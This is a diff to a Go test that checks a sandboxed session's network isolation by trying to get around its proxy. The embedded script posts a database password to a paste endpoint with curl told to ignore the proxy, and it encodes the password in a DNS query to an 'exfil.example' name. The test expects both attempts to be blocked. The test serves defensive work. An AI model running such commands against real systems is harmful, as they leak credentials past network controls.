@@ -24,18 +24,22 @@ import (
 // sessionNetworkScript plays programs that do not go through HTTPS_PROXY:
 // a launcher that asks systemd --user to run a command outside the session,
 // curl told to ignore the proxy, a raw connection to a public address that
-// carries nothing, a raw connection to a service on the host's loopback, a
-// server the session starts itself, and a DNS query whose name carries the
-// value. Each step writes its result to a file in $1.
+// carries nothing, a raw connection to a service on the host's loopback,
+// servers the session starts itself (one of them never answering), a closed
+// loopback port, and a DNS query whose name carries the value. Each step
+// writes its result to a file in $1.
 const sessionNetworkScript = `set -u
 . ./.env
 if command -v systemd-run >/dev/null; then
   systemd-run --user --quiet --wait true >"$1/systemd.out" 2>&1; echo $? > "$1/systemd"
 fi
-curl --noproxy '*' -sS -o "$1/noproxy.body" -w '%{http_code}' --data-urlencode "p=$DB_PASSWORD" \
+# The sandbox resolves the test hosts to loopback, which stays in the
+# session: name a public address, as a real lookup would give.
+curl --noproxy '*' --resolve "` + harness.OtherHost + `:443:203.0.113.20" \
+  -sS -o "$1/noproxy.body" -w '%{http_code}' --data-urlencode "p=$DB_PASSWORD" \
   "https://` + harness.OtherHost + `/paste" > "$1/noproxy" 2>"$1/noproxy.err" || true
 python3 - "$1" "$HOST_BANNER_PORT" "$DB_PASSWORD" <<'PY'
-import socket, sys, threading, struct
+import os, socket, sys, threading, struct
 out, banner_port, value = sys.argv[1], int(sys.argv[2]), sys.argv[3]
 def save(name, text):
     open(out + "/" + name, "w").write(text)
@@ -46,25 +50,43 @@ try:
     save("raw-public", "eof" if s.recv(100) == b"" else "data")
 except Exception as e:
     save("raw-public", "error " + type(e).__name__)
-# A raw connection to the host's loopback: relayed.
+# The host's loopback is not the session's: its service is not reached.
 try:
     s = socket.create_connection(("127.0.0.1", banner_port), timeout=20)
     s.settimeout(20)
-    save("raw-loopback", s.recv(100).decode(errors="replace"))
+    save("raw-loopback", "reached " + s.recv(100).decode(errors="replace"))
 except Exception as e:
     save("raw-loopback", "error " + type(e).__name__)
-# A server the session starts itself on loopback: reached inside the session.
-srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-srv.bind(("127.0.0.1", 18765)); srv.listen()
-def serve():
-    c, _ = srv.accept(); c.sendall(b"inside"); c.close()
-threading.Thread(target=serve, daemon=True).start()
+# Servers the session starts itself on loopback, IPv4 and IPv6: reached
+# inside the session; one that never answers holds up nothing else.
+hung = socket.socket(); hung.bind(("127.0.0.1", 18764)); hung.listen()
+held = socket.create_connection(("127.0.0.1", 18764), timeout=5)
+def server(family, host, port, text):
+    srv = socket.socket(family); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    srv.bind((host, port)); srv.listen()
+    def serve():
+        while True:
+            c, _ = srv.accept(); c.sendall(text); c.close()
+    threading.Thread(target=serve, daemon=True).start()
+server(socket.AF_INET, "127.0.0.1", 18765, b"inside")
 try:
-    s = socket.create_connection(("127.0.0.1", 18765), timeout=20)
-    s.settimeout(20)
-    save("local-server", s.recv(100).decode(errors="replace"))
+    server(socket.AF_INET6, "::1", 18766, b"inside6")
+except OSError as e:
+    save("local-server6", "no IPv6 " + type(e).__name__)
+for name, host, port in [("local-server", "127.0.0.1", 18765), ("local-server6", "::1", 18766)]:
+    try:
+        s = socket.create_connection((host, port), timeout=5)
+        s.settimeout(5)
+        save(name, s.recv(100).decode(errors="replace"))
+    except Exception as e:
+        if name != "local-server6" or not os.path.exists(out + "/" + name):
+            save(name, "error " + type(e).__name__)
+# A closed loopback port refuses the connection, as outside a session.
+try:
+    socket.create_connection(("127.0.0.1", 18767), timeout=5)
+    save("closed", "connected")
 except Exception as e:
-    save("local-server", "error " + type(e).__name__)
+    save("closed", "error " + type(e).__name__)
 # A DNS query whose name carries the value: refused.
 name = value + ".exfil.example"
 q = struct.pack(">HHHHHH", 0x5c41, 0x0100, 1, 0, 0, 0)
@@ -86,8 +108,9 @@ PY
 // HTTPS_PROXY: systemd-run --user fails, a program that ignores the proxy
 // is still scanned and asked about, a raw connection to a public address
 // that carries nothing is asked about as egress.raw and closed when denied,
-// a raw connection to the host's loopback and a server the session starts
-// itself are reached, and a DNS name carrying the value is refused.
+// the host's loopback service is not reached while the servers the session
+// starts on its own loopback are, a closed loopback port refuses the
+// connection, and a DNS name carrying the value is refused.
 func TestSessionNetwork(t *testing.T) {
 	bin := harness.Require(t)
 	harness.LookPath(t, "curl")
@@ -209,12 +232,19 @@ func TestSessionNetwork(t *testing.T) {
 	if read("raw-public") != "eof" {
 		t.Errorf("the denied raw connection: %s", read("raw-public"))
 	}
-	// 4. Loopback: the host's service is relayed, the session's own server reached.
-	if read("raw-loopback") != "host-banner" {
+	// 4. Loopback is the session's own: the host's service is not reached,
+	// the session's servers are, and a closed port refuses at once.
+	if read("raw-loopback") != "error ConnectionRefusedError" {
 		t.Errorf("raw connection to the host's loopback: %q", read("raw-loopback"))
 	}
 	if read("local-server") != "inside" {
 		t.Errorf("the session's own server: %q", read("local-server"))
+	}
+	if l6 := read("local-server6"); l6 != "inside6" && !strings.HasPrefix(l6, "no IPv6") {
+		t.Errorf("the session's own IPv6 server: %q", l6)
+	}
+	if read("closed") != "error ConnectionRefusedError" {
+		t.Errorf("a closed loopback port in the session: %q", read("closed"))
 	}
 	// 5. The DNS name carrying the value was refused.
 	if read("dns") != "rcode 5" {
